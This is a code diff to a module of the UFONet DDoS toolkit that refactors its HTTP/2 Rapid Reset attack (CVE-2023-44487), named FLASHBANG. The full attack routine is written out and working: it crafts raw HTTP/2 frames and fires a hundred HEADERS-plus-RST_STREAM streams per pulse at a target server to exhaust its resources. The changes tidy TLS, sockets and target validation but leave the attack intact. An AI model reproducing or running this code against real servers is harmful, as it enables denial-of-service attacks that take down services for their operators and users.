@@ -9,14 +9,33 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
-from core._target import target_host_port
-import sys, socket, ssl, struct, random
-from urllib.parse import urlparse
+from core.mods._http_attack import (
+    AttackError,
+    MAX_CONCURRENCY,
+    AttackStats,
+    SocketRegistry,
+    bounded_int,
+    close_socket,
+    effective_concurrency,
+    make_tls_context,
+    parse_target,
+    resolve_target,
+)
+import socket
+import struct
 
 # UFONet HTTP/2 Rapid Reset (FLASHBANG) - CVE-2023-44487
 # opens many HEADERS frames then immediately sends RST_STREAM, exhausting backend resources
+#
+# The historical count-based weapon.  It keeps its original
+# "rounds = number of pulses" semantics, but the implementation was rewritten:
+# the old one forced CERT_NONE, resolved the hostname a second time (a
+# DNS-rebinding window), never closed the socket when the TLS handshake
+# failed and had no private/special-target guard.
 
 H2_PREFACE = b'PRI * HTTP/2.0\r\n\r\nSM\r\n\r\n'
+STREAMS_PER_PULSE = 100
+
 
 def _h2_frame(payload, ftype, flags, stream_id):
     return struct.pack('>I', len(payload))[1:] + bytes([ftype, flags]) + struct.pack('>I', stream_id & 0x7fffffff) + payload
@@ -45,60 +64,93 @@ def _hpack_get_minimal(authority):
         return method_get + scheme_https + path_root
     return method_get + scheme_https + path_root + name + auth_len_h + auth_bytes
 
-def flashbangize(target_host, target_port, rounds):
-    n=0
+
+def flashbangize(target_host, target_port, rounds, strict_tls=True, address=None,
+                 socket_registry=None, stats=None):
+    """Fire `rounds` HTTP/2 rapid-reset pulses against one target."""
+    n = 0
+    total = max(1, int(rounds))
     try:
-        ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
-        ctx.check_hostname = False
-        ctx.verify_mode = ssl.CERT_NONE
-        ctx.set_alpn_protocols(['h2'])
-        for x in range(int(rounds)):
+        ctx = make_tls_context(strict_tls, alpn_protocols=('h2',))
+        for x in range(total):
             n += 1
+            raw = None
+            sock = None
             try:
                 raw = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
                 raw.settimeout(8)
-                raw.connect((target_host, target_port))
+                raw.connect((address or target_host, target_port))
+                if socket_registry is not None:
+                    socket_registry.register(raw)
                 sock = ctx.wrap_socket(raw, server_hostname=target_host)
+                if socket_registry is not None:
+                    socket_registry.unregister(raw)
+                    socket_registry.register(sock)
                 if sock.selected_alpn_protocol() != 'h2':
                     print("[Info] [AI] [FLASHBANG] Pulse ["+str(n)+"] target did not negotiate HTTP/2 -> [PASSING!]")
-                    sock.close()
+                    close_socket(sock)
+                    sock = None
                     continue
                 sock.sendall(H2_PREFACE + _settings_frame() + _settings_ack())
                 hpack = _hpack_get_minimal(target_host)
-                streams_per_pulse = 100
                 buf = b''
-                for sid in range(1, streams_per_pulse * 2, 2):
+                for sid in range(1, STREAMS_PER_PULSE * 2, 2):
                     buf += _headers_frame(sid, hpack)
                     buf += _rst_stream(sid)
                 sock.sendall(buf)
-                print("[Info] [AI] [FLASHBANG] Pulse ["+str(n)+"] fired ["+str(streams_per_pulse)+"] HEADERS+RST_STREAM streams -> [HIT!]")
-                try:
-                    sock.shutdown(socket.SHUT_RDWR)
-                except Exception:
-                    pass
-                sock.close()
+                if stats is not None:
+                    stats.increment("pulses")
+                    stats.increment("streams", STREAMS_PER_PULSE)
+                print("[Info] [AI] [FLASHBANG] Pulse ["+str(n)+"] fired ["+str(STREAMS_PER_PULSE)+"] HEADERS+RST_STREAM streams -> [HIT!]")
+                close_socket(sock)
+                sock = None
             except Exception as e:
                 print("[Error] [AI] [FLASHBANG] Pulse ["+str(n)+"] failed: " + type(e).__name__)
+            finally:
+                if sock is not None:
+                    if socket_registry is not None:
+                        socket_registry.unregister(sock)
+                    close_socket(sock)
+                elif raw is not None:
+                    if socket_registry is not None:
+                        socket_registry.unregister(raw)
+                    close_socket(raw)
     except Exception:
         print("[Error] [AI] [FLASHBANG] Failing to engage... -> Is still target online? -> [Checking!]")
 
+
 class RAPIDRESET(object):
+    def __init__(self, strict_tls=True, allow_private=False):
+        self.strict_tls = bool(strict_tls)
+        self.allow_private = bool(allow_private)
+
     def attacking(self, target, rounds):
         print("[Info] [AI] HTTP/2 Rapid Reset (FLASHBANG) is ready to fire: [", rounds, "pulses ]")
-        port = 443
-        target, port = target_host_port(target)
-        if '/' in target:
-            target = target.split('/', 1)[0]
-        if ':' in target:
-            target, _p = target.rsplit(':', 1)
-            try:
-                port = int(_p)
-            except Exception:
-                pass
         try:
-            ip = socket.gethostbyname(target)
-        except Exception:
-            ip = target
-        if ip == "127.0.0.1" or ip == "localhost":
-            print("[Info] [AI] [FLASHBANG] Targeting 'localhost' -> [OK!]\n")
-        flashbangize(target, port, rounds)
+            parsed = parse_target(target)
+            resolved = resolve_target(
+                parsed,
+                allow_private=getattr(self, 'allow_private', False),
+            )
+        except AttackError as exc:
+            print("[Error] [AI] [FLASHBANG] Invalid target -> [" + str(exc) + "]")
+            return
+        host = resolved.target.host
+        port = resolved.target.port
+        address = resolved.addresses[0][3]
+        total = max(1, int(rounds))
+        concurrency = effective_concurrency(
+            bounded_int(total, 'rounds', 1, MAX_CONCURRENCY))
+        socket_registry = SocketRegistry()
+        stats = AttackStats()
+        flashbangize(
+            host,
+            port,
+            total,
+            strict_tls=getattr(self, 'strict_tls', True),
+            address=address,
+            socket_registry=socket_registry,
+            stats=stats,
+        )
+        socket_registry.close_all()
+        print("[Info] [AI] [FLASHBANG] Complete: pulses=" + str(stats.get("pulses")))
